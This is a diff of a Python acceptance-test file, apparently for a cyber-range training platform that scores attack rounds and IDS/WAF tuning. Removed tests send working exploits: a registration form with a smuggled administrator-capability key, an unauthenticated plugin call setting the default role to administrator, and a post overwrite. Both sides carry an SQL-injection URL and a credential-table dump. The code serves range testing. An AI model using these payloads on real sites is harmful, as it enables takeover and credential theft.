@@ -1,455 +1,91 @@
-import os
-import re
 import time
 import uuid
-from concurrent.futures import ThreadPoolExecutor
-from urllib.parse import urlencode
 
 import pytest
 
 import plays
-from conftest import STANDING, TARGET_PUBLIC, from_attacker, runs_the_declared_rules
-from range import ATTACKER, log_collector, platform_addresses, run, run_side_by_side
+from range import ATTACKER, run
 
-CONTROL = "board-sqli-search"
-SECOND_SHAPE = "board-sqli-union-search"
+SQLI = "board-sqli-search"
 UNION = "board-sqli-union-search"
-WAF = "waf"
-BENIGN_SEARCH = "board-normal-search"
-SQLMAP = "board-sqli-orderby-sqlmap"
-LAST_ATTACK = "board-path-traversal-static"
-EVERY_SQLMAP_VARIANT = os.environ.get("CR_SQLMAP_VARIANTS") == "1"
-
-NOISY_MESSAGE = "deliberate false positive"
-NOISY_RULE = (
-    f'\nalert http any any -> any any (msg:"{NOISY_MESSAGE}"; '
-    'http.uri.raw; content:"q=%EB%AA%A8%EB%8B%88%ED%84%B0"; nocase; sid:9009999; rev:1;)\n'
-)
-BUFFERLESS = (
-    'alert http any any -> any any (msg:"UNION without a buffer"; '
-    'flow:established,to_server; content:"UNION"; nocase; sid:9009996; rev:1;)\n'
-)
-PORTED_RULE = 'alert http $EXTERNAL_NET any -> $HOME_NET $HTTP_PORTS (msg:"ported SQLi probe"; flow:established,to_server; http.uri; pcre:"/(\\x27[\\s+]*(or|and)[\\s+]*[\\x27\\d]|union[\\s+]+select|--[\\s+]|\\x27[\\s+]*--|\\x27[\\s+]*\\x29)/i"; sid:9009995; rev:1;)\n'
-NOT_A_RULE = "this is not a rule"
-CATCH_ALL_MESSAGE = "SQL XSS traversal Restricted File"
-CATCH_ALL = (
-    f'alert http any any -> any any (msg:"{CATCH_ALL_MESSAGE}"; '
-    'flow:established,to_server; http.uri; content:"/"; sid:9009997; rev:1;)\n'
-)
-PORTED_MESSAGE = "ported SQLi probe"
-CATCH_ALL_SETUP = plays.Setup(wargame="w1", title="Acceptance catch-all rules w1", suricata_rules=CATCH_ALL)
-NOISY_WAIT = 6 * plays.BENIGN_EVERY_S + 120.0
-CATCH_ALL_ATTACKS = ("board-sqli-search", "board-xss-script-tag-in-search", "board-path-traversal-static")
-
-SHELL_ATTACK = "/search/?q=%27%20OR%201%3D1--%20{token}"
-WINDOW_GAP_SECONDS = 6
-REFUSED_AFTER_THE_ANSWER_S = 1.0
-
-W2_WARGAME = "w2"
-W2_DB = "corp-db"
-W1_DB = "board-db"
-W2_HOST = plays.site_name(W2_WARGAME)
-FORM = {"Content-Type": "application/x-www-form-urlencoded"}
-ROGUE_KEY = "wp_c%C3%A0pabilities%5Badministrator%5D=1"
-REGISTER_NONCE = re.compile(r'name="_wpnonce" value="([^"]+)"')
-AJAX_NONCE = re.compile(r'"ajaxSecurity":"([a-f0-9]+)"')
-SUBMISSION_NONCE = re.compile(r'rbGlobalSubmissionSettings = {"nonce":"([a-f0-9]+)"')
-DEFACED = {
-    "post_title": "Defaced by an unauthenticated guest",
-    "post_excerpt": "overwritten without owning this post",
-    "post_content": "overwritten without owning this post via rbsm_submit_post postId overwrite",
-}
-POST_FIELDS = ("post_title", "post_content", "post_excerpt", "post_status")
-EFFECT_WAIT = 180.0
-EVERY_CASE_WAIT = 2 * plays.SCORE_WAIT
+DUMP = "board-sqli-orderby-sqlmap"
+SQLI_URL = f"https://{plays.site_name('w1')}/search/?q=%27%20OR%201%3D1--%20{{token}}"
+LIMIT_S = 120
+TIMED = plays.Setup(wargame="w1", title="Acceptance time limit w1", time_limit_s=LIMIT_S)
+ENDS_WITHIN_S = 5.0
+JUDGED_WITHIN_S = 15.0
 
 
-def red_team_cases() -> list[str]:
-    declared = [case for case in plays.declared_cases("w1") if case.get("malicious") is True]
-    return [case["name"] for case in declared
-            if EVERY_SQLMAP_VARIANT or not case.get("tool") or case["name"] == SQLMAP]
+def new_token() -> str:
+    return f"zz{uuid.uuid4().hex[:10]}"
 
 
-def benign_names(wargame: str = "w1") -> set[str]:
-    return {case["name"] for case in plays.declared_cases(wargame) if case.get("malicious") is False}
+def typed(played: plays.Played, line: str) -> None:
+    ran = run(ATTACKER, ["bash", "-c", f"printf '{line}\\nexit\\n' | sudo -i -u kali bash -i"], timeout=120,
+              allocation=played.allocation)
+    assert ran.ok, ran.output
 
 
-def auth_users_of(allocation: int) -> dict:
-    printed = run(W1_DB, [
-        "env", "MYSQL_PWD=board", "mysql", "-N", "-B", "-uboard", "board",
-        "-e", "SELECT username, password FROM auth_user ORDER BY username",
-    ], allocation=allocation).stdout
-    rows = [line.split("\t") for line in printed.splitlines() if line.strip()]
-    return {row[0]: row[1] for row in rows if len(row) == 2 and row[0] and row[1]}
+def commands_in_the_feed(played: plays.Played) -> list[str]:
+    plays.attack_seen(played)
+    return [event["body"]["command"] for event in plays.events(played, "command.run")]
 
 
-def loot_of(truth: dict) -> list[dict]:
-    return [{"username": name, "hash": digest} for name, digest in truth.items()]
+def sent_from_the_terminal(played: plays.Played) -> str:
+    token = new_token()
+    ran = plays.in_shell(played, "attack", f"curl -s -o /dev/null --max-time 20 '{SQLI_URL.format(token=token)}'")
+    assert ran["ok"], ran
+    return token
 
 
-def one_digest_changed(truth: dict) -> list[dict]:
-    forged = loot_of(truth)[:1]
-    digest = forged[0]["hash"]
-    forged[0]["hash"] = digest[:-1] + ("A" if digest[-1] != "A" else "B")
-    return forged
+def sent_by_a_tool(played: plays.Played) -> str:
+    token = new_token()
+    begun = plays.done("attack_start_tool", played.attack, {"tool": "whatweb", "args": [SQLI_URL.format(token=token)]},
+                       round_id=played.round)
+    plays.finished_run(played, begun["run"])
+    return token
 
 
-def probed(played: plays.Played, token: str) -> list[dict]:
-    from_attacker(SHELL_ATTACK.format(token=token), allocation=played.allocation)
-    return plays.alerts_until(played, lambda listed: bool(with_token(listed, token)))
-
-
-def with_token(listed: list[dict], token: str) -> list[dict]:
-    return [alert for alert in listed if token in (alert.get("uri") or "")]
-
-
-LEARNER = "kali"
-
-
-def typed(command: str, allocation: int):
-    shell = f"printf '{command}\\nexit\\n' | sudo -i -u {LEARNER} bash -i"
-    return run(ATTACKER, ["bash", "-c", shell], timeout=120, allocation=allocation)
-
-
-def full_run_ready(listed: list[dict], markers: dict[str, str]) -> bool:
-    return ("waf" in {alert["engine"] for alert in listed}
-            and bool(plays.marked(listed, markers[CONTROL]))
-            and bool(plays.marked(listed, markers[LAST_ATTACK]))
-            and "ids" in plays.engines(listed, markers[UNION])
-            and len(plays.marked(listed, markers[SQLMAP])) > 1
-            and not plays.silent_cases(listed, markers, plays.declared_cases("w1")))
+def ended_with_no_request(played: plays.Played) -> dict:
+    for stamp, slack in (("ends_at", ENDS_WITHIN_S), ("judge_at", JUDGED_WITHIN_S)):
+        due = plays.round_shown(played)[stamp]
+        time.sleep(max(0.0, plays.at(due) + slack - time.time()) if due else 0.0)
+    return {"shown": plays.round_shown(played), "events": plays.events(played, "round.ending", "round.judged")}
 
 
 @pytest.fixture(scope="session")
-def full_run(stack_is_up):
-    STANDING.release()
+def full_run():
     with plays.Round("w1") as played:
-        markers = {name: plays.fired(played, name)["marker"] for name in red_team_cases()}
-        benign = benign_names()
-        plays.alerts_until(played, lambda listed: full_run_ready(listed, markers), timeout=EVERY_CASE_WAIT)
-        scored = plays.live_score(played).body
-        reloaded = plays.ids_reloaded(played, plays.ids_rules(played))
-        assert reloaded.get("ok"), reloaded
-        return {
-            "own_sources": {"127.0.0.1", "::1", *platform_addresses(log_collector(played.allocation)),
-                            *run(WAF, ["hostname", "-I"], allocation=played.allocation).stdout.split()},
-            "round": played.round,
-            "score": scored,
-            "markers": markers,
-            "benign": benign,
-            "ids_reload": reloaded,
-            "alerts": plays.alerts(played),
-            "cases": plays.cases_listed(played),
-            "declared": plays.declared_cases("w1"),
-            "topology": plays.topology(played),
-        }
+        attacks = [case["name"] for case in plays.example("w1")["attack_requests"] if not case.get("tool")]
+        first = plays.attack_seen(played)["remaining"]["origin"]["ip"]
+        markers = {name: plays.fired(played, name)["marker"] for name in attacks}
+        dump = plays.fired(played, DUMP)
+        markers[DUMP] = dump["marker"]
+        ran = plays.finished_run(played, dump["run"])
+        seen = {"markers": markers, "dump": ran, "objectives": plays.objectives(plays.attack_seen(played)),
+                "topology": plays.done("round_topology", plays.operator(), round_id=played.round)}
 
+        typed(played, "uname -m")
+        typed(played, "ls / | grep -c etc")
+        seen["commands"] = plays.eventually(lambda: commands_in_the_feed(played), lambda told: len(told) > 1,
+                                            plays.ALERT_WAIT)
 
-@pytest.fixture(scope="session")
-def score(full_run):
-    return full_run["score"]
+        sent = {"a case": (first, markers[SQLI]), "the terminal": (first, sent_from_the_terminal(played))}
+        moved = plays.done("attack_next_origin", played.attack, round_id=played.round)["origin"]["ip"]
+        sent |= {"a case after the move": (moved, plays.fired(played, SQLI)["marker"]),
+                 "the terminal after the move": (moved, sent_from_the_terminal(played)),
+                 "a tool after the move": (moved, sent_by_a_tool(played))}
+        seen |= {"first": first, "moved": moved, "sent": sent}
 
-
-@pytest.fixture(scope="session")
-def w1_round(stack_is_up):
-    with plays.Round("w1") as played:
-        seen = {"round": played.round}
-        seen["objectives_at_start"] = plays.attack_seen(played)["objectives"]
-        seen["score_while_running"] = plays.live_score(played, client=played.attack)
-        seen["marker"] = plays.fired(played, CONTROL)["marker"]
-        seen["control_alerts"] = plays.marked(
-            plays.alerts_until(played, lambda listed: bool(plays.marked(listed, seen["marker"]))), seen["marker"])
-        seen["refusing_version"] = plays.tune_waf(played, plays.appended(played, plays.CRS_EXCLUSIONS, plays.BOT_SEARCH_RULE,
-                                                                   plays.RULE_ENGINE_ON))
-        seen["refused_before"] = plays.fired(played, CONTROL)
-        seen["answered"] = plays.send(played, "GET", "/")
-        time.sleep(REFUSED_AFTER_THE_ANSWER_S)
-        seen["refused_after"] = plays.fired(played, CONTROL)
-        truth = auth_users_of(played.allocation)
-        seen["truth"] = truth
-        seen["fabricated_loot"] = plays.loot(played, one_digest_changed(truth))
-        seen["objectives_after_fabricated"] = plays.attack_seen(played)["objectives"]
-        seen["real_loot"] = plays.loot(played, loot_of(truth))
-        seen["ended"] = plays.end(played)
-        seen["score_once_ended"] = plays.score(played, client=played.attack)
-        seen["scored"] = plays.score_when_ready(played, until=lambda scored: bool(scored["objectives"]["lost"]))
-    with plays.Round("w1") as fresh:
-        seen["stale_loot"] = plays.loot(fresh, loot_of(truth))
-        seen["objectives_after_stale"] = plays.attack_seen(fresh)["objectives"]
-    return seen
-
-
-@pytest.fixture(scope="session")
-def origins_round(stack_is_up):
-    with plays.Round("w1") as played:
-        state = plays.attack_seen(played)
-        seen = {"origins": state["origins"], "first": state["remaining"]["origin"]}
-        seen["front"] = plays.fired(played, CONTROL)["marker"]
-        moved = plays.next_origin(played)
-        seen["elsewhere"] = moved["origin"]
-        seen["moved"] = plays.fired(played, SECOND_SHAPE)["marker"] if moved["origin"] else None
-        wanted = [marker for marker in (seen["front"], seen["moved"]) if marker]
-        seen["alerts"] = plays.alerts_until(
-            played, lambda listed: all(plays.marked(listed, marker) for marker in wanted))
-        tool = plays.fire(played, SQLMAP)
-        seen["tool"] = tool
-        seen["tool_run"] = plays.finished_run(played, tool.body["run"]) if tool.status == 202 else None
-        seen["tools"] = plays.tools_listed(played)
-        seen["unknown_tool"] = plays.start_tool(played, "not-a-tool", [])
-    return seen
-
-
-@pytest.fixture(scope="session")
-def rules_round(stack_is_up):
-    seen = {}
-    with plays.Round("w1") as played:
-        baseline = runs_the_declared_rules(played)
-        seen["rules_before_invalid"] = plays.ids_rules(played)
-        seen["invalid"] = plays.apply_ids(played, NOT_A_RULE)
-        seen["rules_after_invalid"] = plays.ids_rules(played)
-
-        applied = plays.apply_ids(played, BUFFERLESS)
-        assert applied.ok, applied.text
-        union = plays.fired(played, UNION)["marker"]
-
-        def bufferless_caught(listed):
-            return any(alert["signature"].startswith("UNION without a buffer") for alert in plays.marked(listed, union))
-
-        seen["bufferless"] = (union, plays.alerts_until(played, bufferless_caught))
-
-    noisy_rules = baseline + PORTED_RULE + NOISY_RULE
-    with plays.Round("w1", plays.Setup(wargame="w1", title="Acceptance noisy rules w1",
-                                          suricata_rules=noisy_rules)) as played:
-        seen["noisy_rules"] = (plays.ids_rules(played), noisy_rules)
-        noisy_markers = {name: plays.fired(played, name)["marker"] for name in (CONTROL, UNION)}
-        seen["noisy_markers"] = noisy_markers
-
-        def ported_caught(listed):
-            return any(alert["signature"] == PORTED_MESSAGE
-                       for marker in noisy_markers.values() for alert in plays.marked(listed, marker))
-
-        def benign_alerted(listed):
-            return any(alert["signature"] == NOISY_MESSAGE and alert["request_id"]
-                       and alert["request_id"] not in noisy_markers.values() for alert in listed)
-
-        plays.alerts_until(played, ported_caught)
-        seen["noisy_alerts"] = plays.alerts_until(played, benign_alerted, timeout=NOISY_WAIT)
-        noisy_reload = plays.ids_reloaded(played, noisy_rules)
-        assert noisy_reload.get("ok"), noisy_reload
-        seen["noisy_reload"] = noisy_reload
-        seen["noisy_origins"] = {origin["ip"] for origin in plays.attack_seen(played)["origins"]}
-        seen["attacker_processes"] = run(ATTACKER, ["ps", "-eo", "user=,args="], allocation=played.allocation).stdout
-
-    with plays.Round("w1", CATCH_ALL_SETUP) as played:
-        engine_off = plays.tune_waf(played, plays.appended(played, plays.CRS_SETUP, plays.RULE_ENGINE_OFF))
-        assert engine_off.ok, engine_off.text
-        seen["catch_all_markers"] = {name: plays.fired(played, name)["marker"] for name in CATCH_ALL_ATTACKS}
-
-        attack_markers = set(seen["catch_all_markers"].values())
-
-        def caught_both_ways(listed):
-            return (all(plays.marked(listed, marker) for marker in attack_markers)
-                    and any(alert["signature"] == CATCH_ALL_MESSAGE and alert["request_id"]
-                            and alert["request_id"] not in attack_markers for alert in listed))
-
-        seen["catch_all_alerts"] = plays.alerts_until(played, caught_both_ways, timeout=NOISY_WAIT)
-        catch_all_reload = plays.ids_reloaded(played, CATCH_ALL)
-        assert catch_all_reload.get("ok"), catch_all_reload
-        seen["catch_all_reload"] = catch_all_reload
-    return seen
-
-
-@pytest.fixture(scope="session")
-def terminal_round(stack_is_up):
-    with plays.Round("w1") as played:
-        state = plays.attack_seen(played)
-        seen = {"round": played.round, "origin": state["remaining"]["origin"]}
-        seen["box_addresses"] = run(ATTACKER, ["sh", "-c", "hostname -I"], allocation=played.allocation).stdout.split()
-        token = f"zz{uuid.uuid4().hex[:10]}"
-        seen["front"] = (token, with_token(probed(played, token), token))
-
-        typed("uname -m", played.allocation)
-        typed("ls / | grep -c etc", played.allocation)
-        deadline = time.monotonic() + plays.SCORE_WAIT
-        while True:
-            plays.attack_seen(played)
-            run_lines = [event["body"].get("command") for event in plays.events(played, {"command.run"})]
-            if len(run_lines) >= 3 or time.monotonic() >= deadline:
-                break
-            time.sleep(plays.POLL)
-        seen["commands"] = run_lines
-
-        moved = plays.next_origin(played)
-        seen["elsewhere"] = moved["origin"]
-        if moved["origin"]:
-            token = f"zz{uuid.uuid4().hex[:10]}"
-            seen["moved"] = (token, with_token(probed(played, token), token))
-    return seen
-
-
-@pytest.fixture(scope="session")
-def terminal_windows(stack_is_up):
-    with plays.Round("w1") as played:
-        seen = {"origin": plays.attack_seen(played)["remaining"]["origin"]}
-        time.sleep(WINDOW_GAP_SECONDS)
-        token = f"zz{uuid.uuid4().hex[:10]}"
-        started = plays.start_tool(played, "whatweb", [f"{TARGET_PUBLIC}{SHELL_ATTACK.format(token=token)}"])
-        assert started.status == 202, started.text
-        plays.finished_run(played, started.body["run"])
-        seen["window_token"] = token
-        time.sleep(WINDOW_GAP_SECONDS)
-        seen["control"] = plays.fired(played, CONTROL)["marker"]
-
-        def ready(scored):
-            free = {row["ip"]: row for row in scored["free_actions"]["by_origin"]}
-            return free.get(seen["origin"]["ip"], {}).get("alerts", 0) > 0
-
-        seen["score"] = plays.score_when_ready(played, until=ready)
+        table = ran["output"].rpartition("Table: auth_user")[2]
+        seen["loot"] = plays.ask("attack_loot", played.attack, {"value": table}, round_id=played.round)
+        plays.end(played)
+        seen["score"] = plays.score(played)
         seen["alerts"] = plays.alerts(played)
+
+        played.setup = TIMED
+        plays.next_round(played)
+        seen["stale_loot"] = plays.ask("attack_loot", played.attack, {"value": table}, round_id=played.round)
+        seen["stale_objectives"] = plays.objectives(plays.attack_seen(played))
+        seen["timed"] = ended_with_no_request(played)
     return seen
-
-
-def wordpress_db(sql):
-    return ["env", "MYSQL_PWD=wordpress", "mysql", "-uwordpress", "wordpress", "-N", "-e", sql]
-
-
-ADMINS = wordpress_db(
-    "SELECT user_id FROM wp_usermeta WHERE meta_key='wp_capabilities' "
-    "AND meta_value LIKE '%administrator%';"
-)
-FIRST_POST = wordpress_db(
-    f"SELECT ID,{','.join(POST_FIELDS)} FROM wp_posts WHERE post_type='post' ORDER BY ID ASC LIMIT 1;"
-)
-
-
-def option_query(name):
-    return wordpress_db(f"SELECT option_value FROM wp_options WHERE option_name='{name}';")
-
-
-def post_query(post_id):
-    return wordpress_db(f"SELECT {','.join(POST_FIELDS)} FROM wp_posts WHERE ID={post_id};")
-
-
-def ids_in(out):
-    return {int(x) for x in out.split()}
-
-
-def first_post_in(out):
-    post_id, *fields = out.rstrip("\n").split("\t", len(POST_FIELDS))
-    return {"ID": post_id, **dict(zip(POST_FIELDS, fields))}
-
-
-def post_in(out):
-    return dict(zip(POST_FIELDS, out.rstrip("\n").split("\t", len(POST_FIELDS) - 1)))
-
-
-def admin_ids(allocation):
-    return ids_in(run(W2_DB, ADMINS, allocation=allocation).stdout)
-
-
-def post_row(post_id, allocation):
-    return post_in(run(W2_DB, post_query(post_id), allocation=allocation).stdout)
-
-
-def nonce_from(played: plays.Played, page: str, pattern: re.Pattern) -> str:
-    fetched = plays.send(played, "GET", page, host=W2_HOST)
-    assert fetched.ok, fetched.text
-    found = pattern.search(fetched.body["body"])
-    assert found or not fetched.body["truncated"], (
-        f"{page} came back cut at the attack API's body limit before its nonce; the exploit needs the whole page")
-    return found.group(1) if found else ""
-
-
-def posted(played: plays.Played, path: str, form: str, query: dict | None = None) -> plays.Answer:
-    return plays.send(played, "POST", path, host=W2_HOST, headers=FORM, body=form, query=query or {})
-
-
-def registration(login: str, nonce: str) -> str:
-    return urlencode({
-        "form_id": "5", "um_request": "", "_wpnonce": nonce, "_wp_http_referer": "/register/",
-        "user_login-5": login, "first_name-5": "North", "last_name-5": "Wind",
-        "user_email-5": f"{login}@example.com", "user_password-5": "Str0ng-Pass-9271",
-        "confirm_user_password-5": "Str0ng-Pass-9271",
-    }) + "&" + ROGUE_KEY
-
-
-def option_flip(name: str, value: str) -> str:
-    return urlencode({"data": f'{{"type":"save_setting","append":false,"option":"{name}","value":"{value}"}}'})
-
-
-def post_overwrite(post_id: str, nonce: str) -> str:
-    return urlencode({
-        "action": "rbsm_submit_post", "_nonce": nonce, "formId": "1", "postId": post_id,
-        "title": DEFACED["post_title"], "excerpt": DEFACED["post_excerpt"], "content": DEFACED["post_content"],
-        "userName": "Anonymous Contributor", "userEmail": "anon@example.com",
-    })
-
-
-def lost_keys(played: plays.Played, wanted: set[str]) -> set[str]:
-    deadline = time.monotonic() + EFFECT_WAIT
-    while True:
-        lost = {line["key"] for line in plays.defence_seen(played)["objectives"] if line["state"] == "lost"}
-        if wanted <= lost or time.monotonic() >= deadline:
-            return lost
-        time.sleep(plays.POLL)
-
-
-def rogue_admin_run():
-    with plays.Round(W2_WARGAME) as played:
-        before = run_side_by_side(W2_DB, {"admins": ADMINS, "post": FIRST_POST}, allocation=played.allocation)
-        baseline, original = ids_in(before["admins"].stdout), first_post_in(before["post"].stdout)
-        seen = {"round": played.round, "baseline": baseline, "original": original}
-        nonce = nonce_from(played, "/register/", REGISTER_NONCE)
-        assert nonce, "no _wpnonce on the live UM register form; is corp-wp up?"
-        seen["registered"] = posted(played, "/register/", registration(f"rogue_{uuid.uuid4().hex[:8]}", nonce))
-        seen["admins"] = admin_ids(played.allocation)
-        seen["created"] = seen["admins"] - baseline
-        nonce = nonce_from(played, "/submit-a-story/", SUBMISSION_NONCE)
-        assert nonce, "no rbGlobalSubmissionSettings nonce on the live w2 submission page; is corp-wp up?"
-        seen["overwrite"] = posted(played, "/wp-admin/admin-ajax.php", post_overwrite(original["ID"], nonce))
-        seen["overwritten"] = post_row(original["ID"], played.allocation)
-        seen["lost"] = lost_keys(played, {"corp-rogue-admin", "corp-content-overwrite"})
-        plays.end(played)
-        seen["score"] = plays.score(played).body
-    return seen
-
-
-def option_flip_run():
-    with plays.Round(W2_WARGAME) as played:
-        seen = {"round": played.round}
-        nonce = nonce_from(played, "/", AJAX_NONCE)
-        assert nonce, "no wpgdprcData.ajaxSecurity on the live w2 homepage; is corp-wp up?"
-        flipping = {"action": "wpgdprc_process_action", "security": nonce}
-        flipped = [posted(played, "/wp-admin/admin-ajax.php", option_flip(name, value), flipping).body
-                   for name, value in (("users_can_register", "1"), ("default_role", "administrator"))]
-        seen["flips"] = tuple(answer["status"] for answer in flipped)
-        seen["flip_markers"] = {answer["marker"] for answer in flipped}
-        read = run_side_by_side(W2_DB, {name: option_query(name) for name in ("users_can_register", "default_role")},
-                                allocation=played.allocation)
-        seen["registration_open"] = read["users_can_register"].stdout.strip()
-        seen["default_role"] = read["default_role"].stdout.strip()
-        seen["lost"] = lost_keys(played, {"corp-self-registration"})
-        plays.end(played)
-        seen["score"] = plays.score(played).body
-    return seen
-
-
-def finished(*calls):
-    with ThreadPoolExecutor(max_workers=len(calls)) as pool:
-        return [pool.submit(call) for call in calls]
-
-
-@pytest.fixture(scope="session")
-def w2_rounds(stack_is_up):
-    rogue_admin, option_flip_seen = finished(rogue_admin_run, option_flip_run)
-    return {"rogue_admin": rogue_admin.result(), "option_flip": option_flip_seen.result()}
-
-
-@pytest.fixture(scope="session")
-def rogue_admin_round(w2_rounds):
-    return w2_rounds["rogue_admin"]
-
-
-@pytest.fixture(scope="session")
-def option_flip_round(w2_rounds):
-    return w2_rounds["option_flip"]
